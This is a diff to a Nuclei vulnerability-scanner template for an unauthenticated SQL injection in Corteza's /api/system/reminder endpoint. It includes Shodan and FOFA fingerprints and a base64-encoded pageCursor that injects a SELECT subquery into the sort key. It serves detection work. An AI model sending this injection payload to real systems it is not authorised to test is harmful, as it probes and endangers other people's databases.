@@ -18,11 +18,17 @@ info:
     cwe-id: CWE-89
   metadata:
     verified: true
-    max-request: 4
+    max-request: 2
     vendor: cortezaproject
     product: corteza
     shodan-query: html:"Corteza doesn't work properly without JavaScript enabled"
-  tags: corteza,sqli,unauth,vuln
+    fofa-query: body="Corteza doesn't work properly without JavaScript enabled"
+  tags: corteza,sqlim,unauth,vuln
+
+variables:
+  probe: "{{rand_text_alpha(12)}}"
+
+flow: http(1) && http(2)
 
 http:
   - raw:
@@ -31,50 +37,25 @@ http:
         Host: {{Hostname}}
         Accept: application/json
 
-      - |
-        GET /api/system/reminder/?sort=id&pageCursor=eyJLIjpbImlkIiwiKFNFTEVDVCBudWNsZWlfZ2hzYV84ajhyX3Byb2JlIEZST00gdXNlcnMpIl0sIktLIjpbW10sW11dLCJWIjpbMCwwXSwiTSI6WyIiLCIiXSwiRCI6W2ZhbHNlLGZhbHNlXSwiUiI6ZmFsc2UsIkxUIjpmYWxzZX0%3D HTTP/1.1
-        Host: {{Hostname}}
-        Accept: application/json
-
-    req-condition: true
     matchers:
       - type: dsl
         dsl:
-          - 'contains(body_1, "\"response\"") && !contains(body_1, "\"error\"")'
-          - 'contains(body_2, "\"error\"") && contains(body_2, "nuclei_ghsa_8j8r_probe")'
-          - 'contains(content_type_2, "application/json")'
+          - 'status_code == 200'
+          - 'contains(body, "\"response\"")'
+          - '!contains(body, "\"error\"")'
+          - 'contains(content_type, "json")'
         condition: and
-
-    extractors:
-      - type: regex
-        part: body_2
-        group: 1
-        regex:
-          - '"message"\s*:\s*"((?:[^"\\]|\\.)+)"'
+        internal: true
 
   - raw:
       - |
-        GET /system/reminder/?sort=id&pageCursor=eyJLIjpbImlkIiwiKFNFTEVDVCAxKSJdLCJLSyI6W1tdLFtdXSwiViI6WzAsMF0sIk0iOlsiIiwiIl0sIkQiOltmYWxzZSxmYWxzZV0sIlIiOmZhbHNlLCJMVCI6ZmFsc2V9 HTTP/1.1
+        GET /api/system/reminder/?sort=id&pageCursor={{base64("{\"K\":[\"id\",\"(SELECT "+probe+" FROM users)\"],\"KK\":[[],[]],\"V\":[0,0],\"M\":[\"\",\"\"],\"D\":[false,false],\"R\":false,\"LT\":false}")}} HTTP/1.1
         Host: {{Hostname}}
         Accept: application/json
 
-      - |
-        GET /system/reminder/?sort=id&pageCursor=eyJLIjpbImlkIiwiKFNFTEVDVCBudWNsZWlfZ2hzYV84ajhyX3Byb2JlIEZST00gdXNlcnMpIl0sIktLIjpbW10sW11dLCJWIjpbMCwwXSwiTSI6WyIiLCIiXSwiRCI6W2ZhbHNlLGZhbHNlXSwiUiI6ZmFsc2UsIkxUIjpmYWxzZX0%3D HTTP/1.1
-        Host: {{Hostname}}
-        Accept: application/json
-
-    req-condition: true
     matchers:
       - type: dsl
         dsl:
-          - 'contains(body_1, "\"response\"") && !contains(body_1, "\"error\"")'
-          - 'contains(body_2, "\"error\"") && contains(body_2, "nuclei_ghsa_8j8r_probe")'
-          - 'contains(content_type_2, "application/json")'
+          - 'contains(to_lower(body), to_lower(probe))'
+          - 'contains(content_type, "json")'
         condition: and
-
-    extractors:
-      - type: regex
-        part: body_2
-        group: 1
-        regex:
-          - '"message"\s*:\s*"((?:[^"\\]|\\.)+)"'
